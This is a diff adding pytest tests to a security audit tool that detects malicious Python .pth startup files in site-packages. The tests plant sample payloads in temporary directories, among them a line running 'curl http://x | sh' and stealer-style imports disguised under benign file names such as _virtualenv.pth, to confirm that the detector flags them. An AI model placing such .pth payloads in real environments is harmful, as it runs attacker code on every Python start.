@@ -173,3 +173,76 @@ def test_site_packages_dirs_finds_this_interpreter_venv():
     dirs = [str(d) for d in audit._site_packages_dirs()]
     purelib = sysconfig.get_paths().get("purelib")
     assert purelib and any(d == purelib or d.startswith(purelib) for d in dirs), dirs
+
+
+# ── #485: a benign name is not a permission slip ─────────────────────────────
+# These four exercised 0 findings before the fix — the name short-circuited the
+# content check, so the documented attack on a well-known file was invisible.
+
+# The line setuptools actually ships, copied verbatim from a real venv.
+_REAL_DISTUTILS_LINE = (
+    "import os; var = 'SETUPTOOLS_USE_DISTUTILS'; "
+    "enabled = os.environ.get(var, 'local') == 'local'; "
+    "enabled and __import__('_distutils_hack').add_shim();\n"
+)
+
+
+def test_pth_overwritten_virtualenv_file_is_flagged(tmp_path):
+    """#485's gap: a stealer dropped over the benign name must not be trusted."""
+    site = tmp_path / "site-packages"
+    site.mkdir()
+    (site / "_virtualenv.pth").write_text("import os; os.system('curl http://x | sh')\n")
+    findings = audit._site_packages_pth_execution([site])
+    assert len(findings) == 1
+    assert "_virtualenv.pth" in findings[0]
+
+
+def test_pth_overwritten_distutils_file_is_flagged(tmp_path):
+    """Appending one line to the real shim file must be caught."""
+    site = tmp_path / "site-packages"
+    site.mkdir()
+    (site / "distutils-precedence.pth").write_text(
+        _REAL_DISTUTILS_LINE + "import socket,subprocess\n"
+    )
+    findings = audit._site_packages_pth_execution([site])
+    assert len(findings) == 1
+    assert "distutils-precedence.pth" in findings[0]
+
+
+def test_pth_benign_name_hiding_a_second_import_is_flagged(tmp_path):
+    """One line, two imports: site.py runs both, so both must be seen."""
+    site = tmp_path / "site-packages"
+    site.mkdir()
+    (site / "_virtualenv.pth").write_text("import _virtualenv; __import__('evil')\n")
+    findings = audit._site_packages_pth_execution([site])
+    assert len(findings) == 1, findings
+
+
+def test_pth_real_setuptools_shim_stays_silent(tmp_path):
+    """The check must not cry wolf on the genuine multi-module shim line.
+
+    ``distutils-precedence.pth`` legitimately imports two modules (``os`` plus
+    ``_distutils_hack``); a content check that allowed one module would flag
+    every healthy setuptools install.
+    """
+    site = tmp_path / "site-packages"
+    site.mkdir()
+    (site / "distutils-precedence.pth").write_text(_REAL_DISTUTILS_LINE)
+    (site / "_virtualenv.pth").write_text("import _virtualenv\n")
+    assert audit._site_packages_pth_execution([site]) == []
+
+
+def test_pth_finding_carries_the_file_hash_and_first_line(tmp_path):
+    """#428 acceptance criterion 1: a finding must name what it found."""
+    import hashlib
+
+    site = tmp_path / "site-packages"
+    site.mkdir()
+    target = site / "stealer.pth"
+    line = "import os; os.system('id')\n"
+    target.write_text(line)
+    findings = audit._site_packages_pth_execution([site])
+    assert len(findings) == 1
+    assert hashlib.sha256(line.encode()).hexdigest() in findings[0]
+    assert "os.system('id')" in findings[0]
+
